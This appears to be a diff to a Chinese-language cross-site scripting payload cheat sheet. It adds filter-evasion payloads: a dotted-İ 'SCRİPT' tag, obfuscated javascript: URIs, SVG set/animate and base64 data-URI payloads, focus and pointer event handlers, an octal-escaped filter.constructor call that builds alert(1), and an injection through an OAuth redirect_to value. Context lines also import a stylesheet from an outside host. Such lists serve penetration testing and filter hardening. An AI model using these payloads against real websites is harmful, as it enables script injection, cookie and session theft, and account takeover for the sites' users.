@@ -17,6 +17,7 @@ Payload
 + alert:
     - ``<alert(1) onfocus="attributes[0].value=localName,new onfocus" autofocus tabindex=1>``
 + script:
+    - ``<script/x>alert(1)</script>``
     - ``<script>alert('xss')</script>``
     - ``<script>prompt('xss')</script>``
     - ``<script>\u0061\u006c\u0065\u0072\u0074(1)</script>``
@@ -27,6 +28,16 @@ Payload
     - ``&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;``
     - ``&#x253C;script&#x253E;alert(1)&#x253C;/script&#x3E;``
     - ``\u003Cscript\u003Ealert(1)\u003C/script\u003E``
+    - ``<SCRİPT>alert(1)</SCRİPT>``
+    - ``<SCRİPT/SRC=data:,alert(1)>``
++ javascript:
+    - ``javascript://%250Aalert(1)//``
+    - ``javas&#99ript:1``
+    - ``javascript&colon;1``
+    - ``javascript&#9:1``
+    - ``&#1javascript:1``
+    - ``"javas%0Dcript:1"``
+    - ``%00javascript:1``
 + img
     - ``<img src="x" onerror=alert(1)>``
     - ``<img src="1" onerror=location="javascript:alert(1)">``
@@ -48,10 +59,20 @@ Payload
             document.querySelector('img').onmouseover = function() { prompt(1) }
             </script>
 + svg
+    - ``<svg/on<script><script>load=alert(1)//</script>``
     - ``<svg onload=alert(1)>``
     - ``<svg/onload=alert(1)>``
     - ``<svg><script>alert(1)</script></svg>``
     - ``<svg><script>prompt('xss')</script></svg>``
+    - ``<svg><set onbegin=alert(1)>``
+    - ``<svg><set end=1 onend=alert(1)>``
+    - ``<svg><a><rect width=99% height=99% /><animate attributeName=href to=javascript:alert(1)>``
+    - ``<svg><a><rect width=99% height=99% /><animate attributeName=href values=javascript:alert(1)>``
+    - ``<svg><a><rect width=99% height=99% /><animate attributeName=href to=0 from=javascript:alert(1)>``
+    - ``<svg><use xlink:href=data:image/svg%2Bxml;base64,PHN2ZyBpZD0ieCIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxuczp4bGluaz0iaHR0cDovL3d3dy53My5vcmcvMTk5OS94bGluayI%2BPGVtYmVkIHhtbG5zPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hodG1sIiBzcmM9ImphdmFzY3JpcHQ6YWxlcnQoMSkiLz48L3N2Zz4=%23x>``
+    - #在chrome中起作用
+        + ``<svg><set attributename=x onbegin=alert(1)>``
+        + ``<svg><animate attributename=x onbegin=alert(1)>``
 + input
     - ``<input value="" onclick=alert('xss') type="text">``
     - ``<input name="name" value="" onmouseover=prompt('xss') bad="">``
@@ -109,8 +130,12 @@ Payload
     一些已经被列入黑名单的关键字或语句安全通过检测，把关键字或语句转换成为 ASCII 码，
     然后再用 String.fromCharCode 还原，因为大多数的过滤系统都不会把 String.fromCharCode
     加以过滤，例如关键字 alert 被过滤掉，那就可以这么利用 alert(document.cookie)
-+ 谷歌事件
-    - ``onpointerrawupdate=(prompt)(123)%3E``   //这个事件只针对谷歌
++ 特殊事件
+    - 谷歌事件 ``onpointerrawupdate=(prompt)(123)%3E``   //这个事件只针对谷歌
+    - ``"onpointerover=alert(1) //``
+    - ``"autofocus onfocusin=alert(1) //``
++ 数组方法动态构造
+    - ``[]['\146\151\154\164\145\162']['\143\157\156\163\164\162\165\143\164\157\162']('\141\154\145\162\164\50\61\51')()`` => ``[]['filter']['constructor']('alert(1)')()``
 
 Chrome XSS auditor bypass
 ---------------------------------------------------
@@ -169,6 +194,11 @@ css
     <div style="background-image:url(javascript:alert(/xss/))">
     <STYLE>@import'http://ha.ckers.org/xss.css';</STYLE>
 
+
+OAuth中可能存在的xss
+---------------------------------------------------
++ OAuth 认证流程中，state 参数的作用通常是防止 CSRF 攻击，并可能包含一个 redirect_to 值，指示用户认证后跳转的目标地址。
++ ``"redirect_to": "test\"><script>alert(document.domain)</script>"``
 
 markdown
 ---------------------------------------------------
